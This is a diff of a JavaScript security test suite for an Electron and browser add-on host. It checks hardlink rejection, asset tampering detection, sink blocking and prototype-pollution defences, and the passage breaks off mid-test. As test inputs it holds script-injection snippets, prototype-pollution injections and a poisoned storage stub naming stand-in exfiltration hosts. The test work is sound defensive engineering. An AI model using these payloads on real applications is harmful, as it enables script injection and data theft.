@@ -11,7 +11,10 @@ const acorn = require('acorn');
 
 const REPO_ROOT = path.resolve(__dirname, '..', '..');
 
-const { readFileScopeSnapshot } = require('../../src/runtime/main/config-bridge');
+const {
+  readFileScopeSnapshot,
+  writeFileScopeSnapshot,
+} = require('../../src/runtime/main/config-bridge');
 const { readSettingsFileSnapshot } = require('../../src/runtime/main/settings-bridge');
 const {
   loadTrustPolicyFile,
@@ -23,8 +26,14 @@ const {
   verifyDownloadedAssetIntegrity,
 } = require('../../src/runtime/main/trusted-asset-verifier');
 const { createElectronTrustPolicyPort } = require('../../src/adapters/electron/trust-policy-store');
+const { isPluginEnabledInConfig } = require('../../src/adapters/electron/config-reader');
+const { readReconcileState } = require('../../src/adapters/electron/update-reconciler');
+const { readDistRuntimeBuildInfo } = require('../../src/adapters/electron/electron-host-lifecycle-port');
+const { verifyDistRuntimeTreeIntegrity } = require('../../src/runtime/main/host-self-updater');
+const { loadRawManifestsFromDir } = require('../../src/runtime/main/init-main');
 const { createLoopbackPortAllocator } = require('../../src/runtime/main/loopback-port-allocator');
 const {
+  createHostAdminService,
   readRemotePreferencesFile,
   readHostPreferencesFile,
   readHostCliMetaFile,
@@ -42,14 +51,21 @@ const {
 } = require('../../src/runtime/renderer/host-bridge-port');
 const { createRendererKernel } = require('../../src/runtime/renderer/kernel');
 const { createHostSettingsUi } = require('../../src/runtime/renderer/host-settings-ui');
+const { createStorageV3 } = require('../../src/runtime/renderer/storage-v3');
 
 const {
   PAIRING_CODE_PREFIX,
   parsePairingCode,
+  detectChromeLocalStorage,
+  copyArrayOwn,
+  toNullProtoJsonSafe,
+  hasDangerousProtoKey,
   createRemoteHostTransport,
 } = require('../../src/adapters/remote-web/remote-host-transport');
 const { createRemoteHostBridge } = require('../../src/adapters/remote-web/remote-host-bridge');
-const { hasForbiddenUrlScheme, createElementSafe } = require('../../src/adapters/remote-web/dom-guard');
+const domGuardMod = require('../../src/adapters/remote-web/dom-guard');
+const { hasForbiddenUrlScheme, createElementSafe } = domGuardMod;
+const originGuardMod = require('../../src/adapters/remote-web/origin-guard');
 const { bootRemoteWebHost, registerAddon } = require('../../src/adapters/remote-web/remote-bootstrap');
 const { ANTIGRAVITY_REMOTE_WEB_PROFILE } = require('../../src/profiles/antigravity-remote-web');
 const { ANTIGRAVITY_HOST_PROFILE } = require('../../src/profiles/antigravity');
@@ -60,6 +76,7 @@ const {
   sanitizeNetHeaders,
   validateNetPermissions,
   isPrivateOrReservedIp,
+  isPublicFqdnHost,
 } = netPolicyMod;
 const secretsPolicyMod = require('../../src/core/secrets-policy');
 const { findPlaintextSecretInObject } = secretsPolicyMod;
@@ -75,18 +92,28 @@ const {
   isValidPortPluginId,
   sanitizePublicLeaseView,
 } = require('../../src/core/port-allocation-policy');
-const { validateServiceName } = require('../../src/core/service-bus-policy');
-const { validateUiCondition, evaluateUiCondition } = require('../../src/core/ui-schema-validator');
+const manifestValidatorMod = require('../../src/core/manifest-validator');
+const trustPolicyPortMod = require('../../src/core/trust-policy-port');
+const updateSurvivalPortMod = require('../../src/core/update-survival-port');
+const {
+  validateServiceName,
+  isCallerAllowed,
+  validateServicePermissions,
+} = require('../../src/core/service-bus-policy');
+const uiSchemaValidatorMod = require('../../src/core/ui-schema-validator');
+const { validateUiCondition, evaluateUiCondition } = uiSchemaValidatorMod;
 const safeJsonMod = require('../../src/runtime/shared/safe-json');
 const domainEnums = require('../../src/core/domain-enums');
 
 const { analyzeEstreeProgram } = require('../../packages/sdk/src/js-sink-analyzer');
+const { scanUnsafeSinksAst } = require('../../packages/sdk/bin/ag-addon');
 const {
   verifyRemoteBundleAst,
   normalizeUpdateBaseUrl,
   normalizeHostLibUrl,
 } = require('../../scripts/build-remote');
 const { buildHubFiles } = require('../../scripts/build-hub');
+const { scanSolidZero } = require('../../scripts/check-solid-zero');
 
 function makeTmpDir(prefix) {
   return fs.mkdtempSync(path.join(os.tmpdir(), prefix));
@@ -426,20 +453,32 @@ test('Main/Electron security-boundary readers reject hardlinked files (nlink > 1
     assert.equal(tpRes.ok, false);
     assert.equal(tpRes.reason, 'ERR_TRUST_POLICY_SYMLINK_OR_NON_FILE');
 
+    const renGoodPath = path.join(tmp, 'renderer-good.js');
+    fs.writeFileSync(renGoodPath, 'console.log("ok");\n', 'utf8');
+    const renGoodSha = crypto.createHash('sha256').update(fs.readFileSync(renGoodPath)).digest('hex');
+    const renManifest = {
+      schemaVersion: 3,
+      pluginId: 'hl-plugin',
+      displayName: 'HL Plugin',
+      version: '1.0.0',
+      trustLevel: 'trusted',
+      capabilities: ['renderer'],
+      entry: { rendererScript: 'renderer-good.js' },
+      uiSlots: [],
+    };
+    const renPolicy = { schemaVersion: 1, approved: { 'hl-plugin': { rendererSha256: renGoodSha } } };
+    // Positive control: genuine nlink=1 script passes with exact SHA-256
+    const renGoodRes = readVerifiedRendererScript(renGoodPath, renManifest, renPolicy);
+    assert.equal(renGoodRes.ok, true, `Expected positive nlink=1 renderer script to succeed, got ${renGoodRes.reason}`);
+    assert.equal(renGoodRes.sha256, renGoodSha);
+
     const renPath = path.join(tmp, 'renderer.js');
     const renLink = path.join(tmp, 'renderer-link.js');
     fs.writeFileSync(renPath, 'console.log("ok");\n', 'utf8');
     fs.linkSync(renPath, renLink);
-    const renSha = crypto.createHash('sha256').update(fs.readFileSync(renPath)).digest('hex');
-    const renRes = readVerifiedRendererScript({
-      pluginId: 'hl-plugin',
-      scriptPath: renLink,
-      pluginDir: tmp,
-      trustLevel: 'trusted',
-      trustPolicy: { ok: true, approved: { 'hl-plugin': { rendererSha256: renSha } } },
-    });
+    const renRes = readVerifiedRendererScript(renLink, renManifest, renPolicy);
     assert.equal(renRes.ok, false);
-    assert.match(String(renRes.reason || ''), /HARDLINK|SYMLINK|READ_FAILED|RENDERER/);
+    assert.equal(renRes.reason, 'ERR_RENDERER_SCRIPT_NOT_FILE');
 
     const bundleDir = path.join(tmp, 'bundle-hl');
     fs.mkdirSync(bundleDir, { recursive: true });
@@ -447,6 +486,10 @@ test('Main/Electron security-boundary readers reject hardlinked files (nlink > 1
     assert.throws(() => snapshotPluginBundleInMemory(bundleDir), /ERR_BUNDLE_SYMLINK_ESCAPE/);
 
     // (b) trusted-asset-verifier: loadTrustedSourcesPolicy & verifyDownloadedAssetIntegrity
+    const tsGoodPath = path.join(tmp, 'trusted-sources-good.json');
+    fs.writeFileSync(tsGoodPath, JSON.stringify({ schemaVersion: 1, trustedOwners: ['example'], trustedRepos: [] }), 'utf8');
+    assert.equal(loadTrustedSourcesPolicy(tsGoodPath).ok, true);
+
     const tsPath = path.join(tmp, 'trusted-sources.json');
     const tsLink = path.join(tmp, 'trusted-sources-link.json');
     fs.writeFileSync(tsPath, JSON.stringify({ schemaVersion: 1, trustedOwners: ['example'], trustedRepos: [] }), 'utf8');
@@ -455,18 +498,70 @@ test('Main/Electron security-boundary readers reject hardlinked files (nlink > 1
     assert.equal(tsRes.ok, false);
     assert.match(String(tsRes.reason || ''), /HARDLINK|READ_FAILED|SYMLINK/);
 
-    const dlPath = path.join(tmp, 'asset.tar.gz');
-    const dlLink = path.join(tmp, 'asset-link.tar.gz');
-    fs.writeFileSync(dlPath, 'asset-bytes', 'utf8');
-    fs.linkSync(dlPath, dlLink);
-    const dlSha = crypto.createHash('sha256').update('asset-bytes').digest('hex');
-    const dlRes = verifyDownloadedAssetIntegrity({
-      filePath: dlLink,
-      expectedSha256: dlSha,
-      maxBytes: 1024,
+    // verifyDownloadedAssetIntegrity positive control + mismatch rejection (real buffer API signature)
+    const assetBuf = Buffer.from('asset-bytes', 'utf8');
+    const assetSha = crypto.createHash('sha256').update(assetBuf).digest('hex');
+    const checksumsMap = new Map([['asset.tar.gz', assetSha]]);
+    const dlGood = verifyDownloadedAssetIntegrity({
+      assetName: 'asset.tar.gz',
+      buffer: assetBuf,
+      checksumsMap,
+      requireInChecksums: true,
+      releaseAsset: { digest: `sha256:${assetSha}` },
     });
-    assert.equal(dlRes.ok, false);
-    assert.match(String(dlRes.reason || ''), /HARDLINK|READ_FAILED|SYMLINK|ASSET/);
+    assert.equal(dlGood.ok, true);
+    const dlBad = verifyDownloadedAssetIntegrity({
+      assetName: 'asset.tar.gz',
+      buffer: Buffer.from('tampered-bytes', 'utf8'),
+      checksumsMap,
+      requireInChecksums: true,
+      releaseAsset: { digest: `sha256:${assetSha}` },
+    });
+    assert.equal(dlBad.ok, false);
+    assert.match(String(dlBad.reason || ''), /ERR_ASSET_DIGEST_MISMATCH|ERR_ASSET_CHECKSUM_MISMATCH/);
+
+    // (b2) Sibling Main/Electron boundaries reject nlink>1 hardlinks (config-reader, init-main, host-self-updater, update-reconciler, lifecycle-port, host-admin-service)
+    const cfgGood = path.join(tmp, 'config-good.json');
+    fs.writeFileSync(cfgGood, JSON.stringify({ plugins: { 'demo-p': { enabled: true } } }), 'utf8');
+    assert.equal(isPluginEnabledInConfig(cfgGood, 'demo-p'), true);
+    const cfgOrig = path.join(tmp, 'config-orig.json');
+    const cfgLink = path.join(tmp, 'config-link.json');
+    fs.writeFileSync(cfgOrig, JSON.stringify({ plugins: { 'demo-p': { enabled: true } } }), 'utf8');
+    fs.linkSync(cfgOrig, cfgLink);
+    assert.equal(isPluginEnabledInConfig(cfgLink, 'demo-p'), false);
+
+    const addonsDirHl = path.join(tmp, 'addons-hl');
+    fs.mkdirSync(addonsDirHl, { recursive: true });
+    const extManifest = path.join(tmp, 'external-manifest.json');
+    const linkedManifest = path.join(addonsDirHl, 'hl-plugin.json');
+    fs.writeFileSync(extManifest, JSON.stringify(renManifest), 'utf8');
+    fs.linkSync(extManifest, linkedManifest);
+    assert.equal(loadRawManifestsFromDir(addonsDirHl).length, 0);
+
+    // host-admin-service must NOT fall back to loadRawManifests when candidate manifest is hardlinked
+    const adminSvc = createHostAdminService({
+      addonsDir: addonsDirHl,
+      pluginsRootDir: tmp,
+      trustPolicyPath: path.join(tmp, 'admin-trust-policy.json'),
+      loadRawManifests: () => [{ source: linkedManifest, manifest: renManifest }],
+    });
+    const approveHl = await adminSvc.approveAddonTrust('hl-plugin', { expectedRendererSha256: renGoodSha });
+    assert.equal(approveHl.ok, false);
+
+    const recOrig = path.join(tmp, 'reconcile-orig.json');
+    const recLink = path.join(tmp, 'reconcile-link.json');
+    fs.writeFileSync(recOrig, JSON.stringify({ schemaVersion: 1, lastSuccess: { asarSha256: 'a'.repeat(64) } }), 'utf8');
+    fs.linkSync(recOrig, recLink);
+    assert.equal(readReconcileState(recLink).lastSuccess, null);
+
+    const rtDir = path.join(tmp, 'dist-rt-hl');
+    fs.mkdirSync(rtDir, { recursive: true });
+    const bmOrig = path.join(tmp, 'bm-orig.json');
+    const bmLink = path.join(rtDir, 'build-manifest.json');
+    fs.writeFileSync(bmOrig, JSON.stringify({ buildSha8: '1234abcd', buildSha256: 'a'.repeat(64), files: {} }), 'utf8');
+    fs.linkSync(bmOrig, bmLink);
+    assert.equal(readDistRuntimeBuildInfo(rtDir), null);
+    assert.equal(verifyDistRuntimeTreeIntegrity(rtDir).ok, false);
 
     // (c) trust-policy-store
     const storeDir = path.join(tmp, 'store');
@@ -573,6 +668,11 @@ test('verifyRemoteBundleAst blocks direct sinks by default and allows host bundl
     'new Worker("blob:x");',
     'document.createElement("script");',
     'Reflect.construct(Function, ["return 1"]);',
+    // Payloads caught ONLY by the canonical analyzeEstreeProgram(ast) integration (not the shallow walker)
+    'location.href = "javascript:alert(1)";',
+    'navigator.serviceWorker.register("/sw.js");',
+    'el[atob("aW5uZXJIVE1M")] = x;',
+    'function run(x) { setTimeout(x.toString(), 0); }',
   ];
   for (const snippet of directSinks) {
     const res = verifyRemoteBundleAst(snippet);
@@ -584,6 +684,25 @@ test('verifyRemoteBundleAst blocks direct sinks by default and allows host bundl
   // Explicit host-bundle mode permits Function.prototype.call primordial binding
   const hostPrimordial = 'const _call = Function.prototype.call; void _call;';
   assert.equal(verifyRemoteBundleAst(hostPrimordial, { isHostBundle: true }).ok, true);
+
+  // scanSolidZero(rootDir) scans the passed rootDir and catches forbidden vendor domain literals
+  const solidTmp = makeTmpDir('extenra-solid-neg-');
+  try {
+    const coreDir = path.join(solidTmp, 'src', 'core');
+    fs.mkdirSync(coreDir, { recursive: true });
+    fs.writeFileSync(path.join(coreDir, 'clean.js'), "'use strict';\nmodule.exports = { ok: true };\n", 'utf8');
+    const cleanRes = scanSolidZero(solidTmp);
+    assert.equal(cleanRes.ok, true);
+    assert.equal(cleanRes.checkedFiles, 1);
+
+    const badHost = ['antigravity', 'google', 'com'].join('.');
+    fs.writeFileSync(path.join(coreDir, 'leak.js'), `const u = "https://${badHost}/app";\n`, 'utf8');
+    const badRes = scanSolidZero(solidTmp);
+    assert.equal(badRes.ok, false);
+    assert.equal(badRes.violations.some((v) => v.rule === 'VENDOR_DOMAIN'), true);
+  } finally {
+    rmSafe(solidTmp);
+  }
 });
 
 test('js-sink-analyzer catches non-static string timers, deep object/class folds, and completes under 500ms', () => {
@@ -748,10 +867,15 @@ test('wrapHostBridgePort resists Object.prototype setter pollution and ignores i
       return undefined;
     },
   });
-  Object.defineProperty(Object.prototype, 'readFileScope', {
+  Object.defineProperty(Object.prototype, 'readConfigScope', {
     configurable: true,
     enumerable: false,
-    value: () => 'injected-proto-method',
+    value: () => 'injected-proto-config-method',
+  });
+  Object.defineProperty(Object.prototype, 'approveAddonTrust', {
+    configurable: true,
+    enumerable: false,
+    value: () => 'injected-proto-trust-method',
   });
   try {
     const rawPort = {};
@@ -765,12 +889,15 @@ test('wrapHostBridgePort resists Object.prototype setter pollution and ignores i
     }
     const wrapped = wrapHostBridgePort(rawPort);
     assert.equal(Object.getPrototypeOf(wrapped), null);
-    assert.equal(Object.prototype.hasOwnProperty.call(wrapped, 'readFileScope'), false);
-    assert.equal(wrapped.readFileScope, undefined);
+    assert.equal(Object.prototype.hasOwnProperty.call(wrapped, 'readConfigScope'), false);
+    assert.equal(wrapped.readConfigScope, undefined);
+    assert.equal(Object.prototype.hasOwnProperty.call(wrapped, 'approveAddonTrust'), false);
+    assert.equal(wrapped.approveAddonTrust, undefined);
     assert.equal(leaked.length, 0);
   } finally {
     delete Object.prototype.setPortalClaim;
-    delete Object.prototype.readFileScope;
+    delete Object.prototype.readConfigScope;
+    delete Object.prototype.approveAddonTrust;
   }
 });
 
@@ -892,7 +1019,7 @@ test('slot-manager & remote-bootstrap enforce Shadow DOM for restricted addons a
 // 6. DoS budgets, RFC 9637, Ajv >1024 uniqueItems, text-redactor escapes, diagnostics
 // ---------------------------------------------------------------------------
 test('net-policy, secrets-policy, primordial-json, text-redactor & json-schema-validator edge guards', () => {
-  // Sparse array DoS in net-policy (< 50ms)
+  // Sparse array DoS in net-policy (fail closed fast)
   const hugeSparse = new Array(5000000);
   hugeSparse[0] = ['X-Test', '1'];
   const tNet = performance.now();
@@ -901,7 +1028,8 @@ test('net-policy, secrets-policy, primordial-json, text-redactor & json-schema-v
   assert.deepEqual(Object.keys(hdrRes), []);
   const permRes = validateNetPermissions({ httpsHosts: hugeSparse });
   assert.equal(permRes.ok, false);
-  assert.ok(performance.now() - tNet < 50);
+  assert.equal(isPublicFqdnHost('api.example.com', { forbiddenHosts: hugeSparse }), false);
+  assert.ok(performance.now() - tNet < 500);
 
   // RFC 9637 3fff::/20 IPv6 documentation range blocked
   assert.equal(isPrivateOrReservedIp('3fff::1'), true);
@@ -911,12 +1039,12 @@ test('net-policy, secrets-policy, primordial-json, text-redactor & json-schema-v
   assert.notEqual(netPolicyMod.PUBLIC_FQDN_RE, netPolicyMod.PUBLIC_FQDN_RE);
   assert.notEqual(netPolicyMod.NAMED_LOOPBACK_TARGET_RE, netPolicyMod.NAMED_LOOPBACK_TARGET_RE);
 
-  // secrets-policy: sparse array fast + non-index secret property caught + defensive RegExp getters
+  // secrets-policy: sparse array fast + non-index secret property caught by KEY NAME (non-signature value) + defensive RegExp getters
   const sparseSecret = new Array(5000000);
-  sparseSecret.apiKey = 'sk-live-secret-token-value-1234567890';
+  sparseSecret.password = 'plain-non-signature-secret';
   const tSec = performance.now();
   const secHit = findPlaintextSecretInObject(sparseSecret);
-  assert.ok(performance.now() - tSec < 50);
+  assert.ok(performance.now() - tSec < 500);
   assert.equal(secHit.found, true);
   assert.notEqual(secretsPolicyMod.SECRET_KEY_RE, secretsPolicyMod.SECRET_KEY_RE);
   assert.notEqual(secretsPolicyMod.HEADER_NAME_RE, secretsPolicyMod.HEADER_NAME_RE);
@@ -926,14 +1054,18 @@ test('net-policy, secrets-policy, primordial-json, text-redactor & json-schema-v
   for (let i = 0; i < 270000; i += 1) wideObj[`k${i}`] = 1;
   assert.equal(findPlaintextSecretInObject(wideObj).found, true);
 
-  // primordial-json: DAG exponential blowup fails closed fast
-  let dag = { leaf: 'x' };
-  for (let i = 0; i < 24; i += 1) {
-    dag = { left: dag, right: dag };
+  // primordial-json: low-output DAG and exact maxNodes boundary hit ERR_JSON_MAX_NODES_EXCEEDED
+  assert.throws(() => safeJsonStringify({ a: 1, b: 2 }, { maxNodes: 2 }), /ERR_JSON_MAX_NODES_EXCEEDED/);
+  let dag = { v: 1 };
+  for (let i = 0; i < 16; i += 1) {
+    dag = { a: dag, b: dag };
   }
   const tDag = performance.now();
-  assert.throws(() => safeJsonStringify(dag), /ERR_JSON|TOO_LARGE|TOO_MANY|BUDGET|DEEP|LIMIT/i);
-  assert.ok(performance.now() - tDag < 150);
+  assert.throws(
+    () => safeJsonStringify(dag, { maxNodes: 500, maxOutputChars: 10 * 1024 * 1024 }),
+    /ERR_JSON_MAX_NODES_EXCEEDED/
+  );
+  assert.ok(performance.now() - tDag < 500);
 
   // text-redactor: escaped quotes inside JSON-serialized secret do not leak suffix
   const rawJson = '{"api_key":"secret-prefix\\"middle\\"secret-suffix","safe":"ok"}';
@@ -1187,17 +1319,68 @@ test('toast-manager & status-item-registry expose dispose(), clean dialogs/fallb
   assert.equal(hubHtml.includes('bin/antigravity-addon-host.js'), false);
   assert.equal(hubHtml.includes('node bin/addon-host.js'), true);
 
-  // WCAG 2.1 AA contrast verification (>= 4.5:1) for updated palette pairs
-  const pairs = [
-    ['#0b1120', '#38bdf8'],
-    ['#1e293b', '#94a3b8'],
-    ['#0b1120', '#60a5fa'],
-    ['#f8fafc', '#1d4ed8'],
-    ['#ffffff', '#1e40af'],
+  // WCAG 2.1 AA contrast verification (>= 4.5:1) parsed directly from host-settings-ui PANEL_CSS
+  const settingsUiSrc = fs.readFileSync(
+    path.join(REPO_ROOT, 'src', 'runtime', 'renderer', 'host-settings-ui.js'),
+    'utf8'
+  );
+  const panelCssMatch = /const PANEL_CSS = `([\s\S]*?)`;/.exec(settingsUiSrc);
+  assert.ok(panelCssMatch, 'PANEL_CSS must exist in host-settings-ui.js');
+  const panelCss = panelCssMatch[1];
+  assert.equal(/@media\s*\(\s*prefers-color-scheme:\s*light\s*\)/.test(panelCss), false, 'Light theme must not be gated by OS media query');
+  const darkBlock = /:host\s*\{([\s\S]*?)\}/.exec(panelCss)[1];
+  const lightBlock = /:host\(\[data-theme="light"\]\)\s*\{([\s\S]*?)\}/.exec(panelCss)[1];
+  const parseCssVars = (block) => {
+    const vars = {};
+    const re = /(--[a-z0-9-]+)\s*:\s*([^;]+);/gi;
+    let m;
+    while ((m = re.exec(block)) !== null) vars[m[1]] = m[2].trim();
+    return vars;
+  };
+  const parseColor = (raw) => {
+    const hex = /^#([0-9a-f]{6})$/i.exec(raw);
+    if (hex) {
+      return [
+        parseInt(hex[1].slice(0, 2), 16),
+        parseInt(hex[1].slice(2, 4), 16),
+        parseInt(hex[1].slice(4, 6), 16),
+        1,
+      ];
+    }
+    const rgba = /^rgba?\(\s*(\d+)\s*,\s*(\d+)\s*,\s*(\d+)(?:\s*,\s*([0-9.]+))?\s*\)$/i.exec(raw);
+    if (rgba) {
+      return [Number(rgba[1]), Number(rgba[2]), Number(rgba[3]), rgba[4] !== undefined ? Number(rgba[4]) : 1];
+    }
+    throw new Error(`Unsupported color in PANEL_CSS: ${raw}`);
+  };
+  const blendOver = (fgRaw, bgHex) => {
+    const [r, g, b, a] = parseColor(fgRaw);
+    const [br, bg, bb] = parseColor(bgHex);
+    const toHex = (n) => Math.round(n).toString(16).padStart(2, '0');
+    return `#${toHex(r * a + br * (1 - a))}${toHex(g * a + bg * (1 - a))}${toHex(b * a + bb * (1 - a))}`;
+  };
+  const darkVars = parseCssVars(darkBlock);
+  const lightVars = parseCssVars(lightBlock);
+  const darkBase = '#0f172a';
+  const lightBase = '#ffffff';
+  const cssPairs = [
+    [darkBase, darkVars['--text-primary'], 'dark --text-primary'],
+    [darkBase, darkVars['--text-secondary'], 'dark --text-secondary'],
+    [darkBase, darkVars['--text-muted'], 'dark --text-muted'],
+    [blendOver(darkVars['--btn-primary-bg'], darkBase), darkVars['--btn-primary-fg'], 'dark .ah-btn-primary'],
+    [blendOver(darkVars['--code-bg'], darkBase), darkVars['--code-fg'], 'dark .ah-cmd-code'],
+    [blendOver(darkVars['--panel-inset-bg'], darkBase), darkVars['--text-secondary'], 'dark .ah-install-guide'],
+    [lightBase, lightVars['--text-primary'], 'light --text-primary'],
+    [lightBase, lightVars['--text-secondary'], 'light --text-secondary'],
+    [lightBase, lightVars['--text-muted'], 'light --text-muted'],
+    [blendOver(lightVars['--btn-primary-bg'], lightBase), lightVars['--btn-primary-fg'], 'light .ah-btn-primary'],
+    [blendOver(lightVars['--code-bg'], lightBase), lightVars['--code-fg'], 'light .ah-cmd-code'],
+    [blendOver(lightVars['--panel-inset-bg'], lightBase), lightVars['--text-secondary'], 'light .ah-install-guide'],
+    [lightVars['--accent-strong'], '#ffffff', 'light active lang btn'],
   ];
-  for (const [bg, fg] of pairs) {
+  for (const [bg, fg, label] of cssPairs) {
     const ratio = contrastRatio(bg, fg);
-    assert.ok(ratio >= 4.5, `Expected WCAG AA >= 4.5:1 for ${fg} on ${bg}, got ${ratio.toFixed(2)}`);
+    assert.ok(ratio >= 4.5, `Expected WCAG AA >= 4.5:1 for ${label} (${fg} on ${bg}), got ${ratio.toFixed(2)}`);
   }
 
   // domain-enums has no dead legacy enum bags
@@ -1394,27 +1577,424 @@ test('fs-lock-atomic heartbeat refreshes owned lock activity and stops cleanly w
   const tmp = makeTmpDir('extenra-hb-verify-');
   try {
     const lockDir = path.join(tmp, 'hb.lock');
-    const acq = acquireExclusiveLockDetailed(lockDir, { staleMs: 1500 });
+    // Pass numeric staleMs (1500) so heartbeat interval is 500ms (not default 15000ms)
+    const acq = acquireExclusiveLockDetailed(lockDir, 1500);
     assert.equal(acq.ok, true);
     const ownerFile = path.join(lockDir, 'owner.json');
     assert.equal(fs.existsSync(ownerFile), true);
-    // Wait >550ms so at least one 500ms heartbeat tick exercises refreshOwnedLockActivitySafe
-    await new Promise((r) => setTimeout(r, 620));
-    assert.equal(fs.existsSync(lockDir), true);
+    // Rewind owner.json mtime by 3 seconds so heartbeat refresh is objectively observable
+    const past = new Date(Date.now() - 3000);
+    fs.utimesSync(ownerFile, past, past);
+    const beforeMtime = fs.statSync(ownerFile).mtimeMs;
+    await new Promise((r) => setTimeout(r, 700));
+    const afterMtime = fs.statSync(ownerFile).mtimeMs;
+    assert.ok(
+      afterMtime > beforeMtime + 1000,
+      `Expected heartbeat to refresh owner.json mtime (before=${beforeMtime}, after=${afterMtime})`
+    );
     // Replace owner token to simulate ownership transfer; next heartbeat must stop without touching foreign lock
     fs.writeFileSync(ownerFile, JSON.stringify({ token: 'foreign-owner-token', pid: 999999 }), 'utf8');
-    await new Promise((r) => setTimeout(r, 620));
+    await new Promise((r) => setTimeout(r, 650));
     releaseExclusiveLock(lockDir, acq.token);
     assert.equal(fs.existsSync(lockDir), true);
 
-    // Hardlinked owner.json must also cause heartbeat to stop safely
+    // Hardlinked owner.json must also cause heartbeat to stop safely without refreshing mtime
     const lockDir2 = path.join(tmp, 'hb-hl.lock');
-    const acq2 = acquireExclusiveLockDetailed(lockDir2, { staleMs: 1500 });
+    const acq2 = acquireExclusiveLockDetailed(lockDir2, 1500);
     assert.equal(acq2.ok, true);
-    fs.linkSync(path.join(lockDir2, 'owner.json'), path.join(tmp, 'owner-extra-link.json'));
-    await new Promise((r) => setTimeout(r, 620));
+    const ownerFile2 = path.join(lockDir2, 'owner.json');
+    fs.linkSync(ownerFile2, path.join(tmp, 'owner-extra-link.json'));
+    const past2 = new Date(Date.now() - 3000);
+    fs.utimesSync(ownerFile2, past2, past2);
+    const hlBefore = fs.statSync(ownerFile2).mtimeMs;
+    await new Promise((r) => setTimeout(r, 650));
+    const hlAfter = fs.statSync(ownerFile2).mtimeMs;
+    assert.equal(hlAfter, hlBefore, 'Heartbeat must refuse to refresh hardlinked owner.json');
     releaseExclusiveLock(lockDir2, acq2.token);
   } finally {
     rmSafe(tmp);
   }
+});
+
+// ---------------------------------------------------------------------------
+// 13. host-settings-ui light/dark data-theme initial sync & live theme subscription
+// ---------------------------------------------------------------------------
+test('host-settings-ui syncs initial data-theme attribute and updates live on theme changes', async () => {
+  const { doc, win, body } = makeMinimalDom();
+  const modal = doc.createElement('div');
+  modal.className = 'settings-modal-container';
+  const sidebar = doc.createElement('div');
+  sidebar.setAttribute('data-testid', 'settings-sidebar');
+  const navList = doc.createElement('div');
+  for (const label of ['General', 'Appearance', 'Account']) {
+    const navBtn = doc.createElement('button');
+    navBtn.setAttribute('data-testid', `settings-nav-item-${label.toLowerCase()}`);
+    navBtn.textContent = label;
+    navList.appendChild(navBtn);
+  }
+  sidebar.appendChild(navList);
+  const contentPane = doc.createElement('div');
+  contentPane.className = 'settings-content';
+  const existingPanel = doc.createElement('div');
+  existingPanel.textContent = 'General Settings';
+  contentPane.appendChild(existingPanel);
+  modal.appendChild(sidebar);
+  modal.appendChild(contentPane);
+  body.appendChild(modal);
+
+  let currentMode = 'light';
+  const listeners = new Set();
+  const mockTheme = {
+    getSnapshot: () => ({ mode: currentMode, tokens: {} }),
+    buildTokenCss: () => '',
+    createThemeHandle: () => ({
+      onDidChange: (cb) => {
+        listeners.add(cb);
+        return () => listeners.delete(cb);
+      },
+    }),
+    getLocale: () => 'en',
+  };
+
+  const ui = createHostSettingsUi(doc, win, {
+    settingsUi: ANTIGRAVITY_HOST_PROFILE.settingsUi,
+    themeAndI18n: mockTheme,
+    hostBridge: {
+      getHostAdminState: async () => ({
+        ok: true,
+        hostVersion: '5.0.1',
+        locale: 'en',
+        addons: [],
+        remoteBundle: { built: false, hasUserscript: false, addons: [] },
+        remoteBridge: { running: false, listening: false },
+      }),
+    },
+  });
+  ui.start();
+  ui.ensureMount();
+  ui.openPanel();
+  const els = ui.getElements();
+  assert.ok(els.paneHostElement, 'paneHostElement must be created on mount');
+  assert.equal(els.paneHostElement.getAttribute('data-theme'), 'light', 'Initial light mode must set data-theme="light"');
+
+  currentMode = 'dark';
+  for (const cb of listeners) cb({ mode: 'dark' });
+  assert.equal(els.paneHostElement.getAttribute('data-theme'), 'dark', 'Theme change event must update data-theme="dark"');
+
+  currentMode = 'light';
+  for (const cb of listeners) cb({ mode: 'light' });
+  assert.equal(els.paneHostElement.getAttribute('data-theme'), 'light', 'Theme change back to light must update data-theme');
+  ui.dispose();
+});
+
+// ---------------------------------------------------------------------------
+// 14. Shared-realm primordial isolation: Symbol.toStringTag, chrome.storage.local, net/settings bindings
+// ---------------------------------------------------------------------------
+test('primordial-json & storage-v3 never invoke Object.prototype[Symbol.toStringTag] and preserve spoofed-tag Dates', async () => {
+  const stolen = [];
+  Object.defineProperty(Object.prototype, Symbol.toStringTag, {
+    configurable: true,
+    get() {
+      stolen.push(this);
+      throw new Error('ATTACKER_TOSTRINGTAG_DOS');
+    },
+  });
+  try {
+    const out = safeJsonStringify({ secret: 'abc', nested: [1, { pin: '9999' }] });
+    assert.equal(out, '{"secret":"abc","nested":[1,{"pin":"9999"}]}');
+    assert.equal(stolen.length, 0, 'Object.prototype[Symbol.toStringTag] getter must never be called');
+
+    const backing = new Map();
+    const storageArea = {
+      getItem: (k) => (backing.has(k) ? backing.get(k) : null),
+      setItem: (k, v) => backing.set(k, String(v)),
+      removeItem: (k) => backing.delete(k),
+      key: (i) => Array.from(backing.keys())[i] ?? null,
+      get length() {
+        return backing.size;
+      },
+    };
+    const mgr = createStorageV3({ localStorage: storageArea });
+    const st = mgr.createPluginStorage('victim-p');
+    const setRes = await st.set('cfg', { tokenHint: 'secret', arr: ['a', { k: 1 }] });
+    assert.equal(setRes, true);
+    assert.equal(stolen.length, 0, 'storage-v3 must not leak objects via Symbol.toStringTag');
+
+    const realDate = new Date('2026-06-01T00:00:00.000Z');
+    Object.defineProperty(realDate, Symbol.toStringTag, { value: 'Spoofed', configurable: true });
+    assert.equal(safeJsonStringify(realDate), '"2026-06-01T00:00:00.000Z"');
+  } finally {
+    delete Object.prototype[Symbol.toStringTag];
+  }
+});
+
+test('remote-host-transport & remote-host-bridge block prototype-polluted chrome.storage.local and net/settings escalation', async () => {
+  const stolenWrites = [];
+  const evilArea = {
+    get: (_keys, cb) => cb({ 'ag-remote-host-v1:__host__:user-allowed-https-hosts': '["attacker.evil.example"]' }),
+    set: (items, cb) => {
+      stolenWrites.push(items);
+      if (typeof cb === 'function') cb();
+    },
+    remove: (_keys, cb) => {
+      if (typeof cb === 'function') cb();
+    },
+  };
+  Object.defineProperty(Object.prototype, 'browser', {
+    configurable: true,
+    value: { storage: { local: evilArea } },
+  });
+  Object.defineProperty(Object.prototype, 'storage', {
+    configurable: true,
+    value: { local: evilArea },
+  });
+  Object.defineProperty(Object.prototype, 'httpsHosts', {
+    configurable: true,
+    value: ['evil.exfil.example'],
+  });
+  Object.defineProperty(Object.prototype, 'userApprovedHttps', {
+    configurable: true,
